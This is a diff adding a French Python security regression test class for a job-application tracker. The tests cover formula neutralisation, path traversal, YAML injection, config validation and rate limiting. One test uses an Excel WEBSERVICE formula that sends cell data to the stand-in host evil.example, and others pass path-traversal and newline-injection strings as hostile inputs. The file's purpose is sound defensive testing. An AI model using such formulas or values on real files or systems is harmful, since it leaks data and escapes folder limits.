@@ -262,6 +262,74 @@ class PrefiltreTest(unittest.TestCase):
             shutil.rmtree(tmp, ignore_errors=True)
 
 
+class SecuriteTest(unittest.TestCase):
+    """Pentest du 03/12/2026 : chaque faille corrigée reste corrigée."""
+
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp()
+        self.m = load_module(self.tmp)
+
+    def tearDown(self):
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def test_formule_excel_neutralisee(self):
+        from openpyxl import Workbook
+        c = Workbook().active['A1']
+        self.m._set_cell(c, self.m._cell('company', '=WEBSERVICE("http://evil.example/?d="&C5)'))
+        self.assertEqual(c.data_type, 's')
+        self.m._set_cell(c, '+33 6 00 00 00 00')
+        self.assertEqual(c.data_type, 's')
+
+    def test_caracteres_de_controle_retires(self):
+        self.assertEqual(self.m._cell('notes', 'abc\x0bdef\x00'), 'abc def ')
+        self.assertEqual(len(self.m._cell('notes', 'x' * 40000)), 32767)
+
+    def test_set_refuse_id_et_no(self):
+        self.m.save_state(sample())
+        for p in ('id=../../Candidatures', 'no=1'):
+            with self.assertRaises(SystemExit):
+                quiet(self.m.set_fields, '3', [p])
+
+    def test_candidats_sans_cles_reservees(self):
+        for k in ('id', 'no', 'interviews', 'stage', 'status', 'approche_directe', 'no_tracker', 'followups'):
+            self.assertIn(k, self.m.RESERVED_KEYS)
+
+    def test_dossier_reste_sous_candidatures(self):
+        for f in ('C:/Users', 'Candidatures/../..', '../x'):
+            self.assertEqual(self.m.dossier_candidature({'folder': f, 'company': ''}), '')
+
+    def test_geo_injection_yaml(self):
+        import geo
+        self.assertEqual(geo._q('a\n# <<< b\n"c"'), '"a\\n# <<< b\\n\\"c\\""')
+        idx = {'pays': {'FR': {'continent': 'europe'}}, 'regions': {}}
+        for bad in ({'sauvegarde_le': 'x\neliminatoires: []'}, {'continents': {'europe\nx: 1': 1}}, {'pays': {'FR': 'haut'}},
+                    {'pays': {'FR': True}}):
+            sel = {'continents': {}, 'pays': {}, 'regions': {}, 'sauvegarde_le': '2026-12-03T09:50:00.000Z', **bad}
+            with self.assertRaises(SystemExit):
+                geo._normaliser(sel, idx)
+        geo._normaliser({'continents': {'europe': 1}, 'pays': {'FR': 0.8}, 'regions': {}, 'sauvegarde_le': '2026-12-03T09:50:00.000Z'}, idx)
+
+    def test_geo_controle_avant_ecriture(self):
+        import geo
+        old = 'eliminatoires: [USA]\ncriteres:\n  geographie: {poids: 15}\n  role: {poids: 25}\ngeographie_zones: {pays: {}}\n'
+        geo.controler(old, old.replace('poids: 15', 'poids: 15, bareme: {}').replace('pays: {}', 'pays: {FR: 1.0}'))
+        for new in (old.replace('[USA]', '[]'), old.replace('poids: 25', 'poids: 0'), old + 'x: [\n'):
+            with self.assertRaises(SystemExit):
+                geo.controler(old, new)
+
+    def test_geo_limite_de_debit(self):
+        sys.path.insert(0, os.path.join(PIPE, 'scripts'))
+        import mcp_geo
+        mcp_geo.APPELS.clear()
+        self.assertFalse(mcp_geo.trop_frequent(1000))
+        self.assertTrue(mcp_geo.trop_frequent(1002))
+        for i in range(1, mcp_geo.MAX_HEURE):
+            mcp_geo.trop_frequent(1000 + 10 * i)
+        self.assertTrue(mcp_geo.trop_frequent(1000 + 10 * mcp_geo.MAX_HEURE))
+        self.assertFalse(mcp_geo.trop_frequent(1000 + 3700))
+        mcp_geo.APPELS.clear()
+
+
 PAGES = [os.path.join(PIPE, *p) for p in (('dashboard', 'index.html'), ('artefacts', 'geographie', 'index.html'),
                                            ('docs', 'guide-pipeline-emploi.html'))]
 
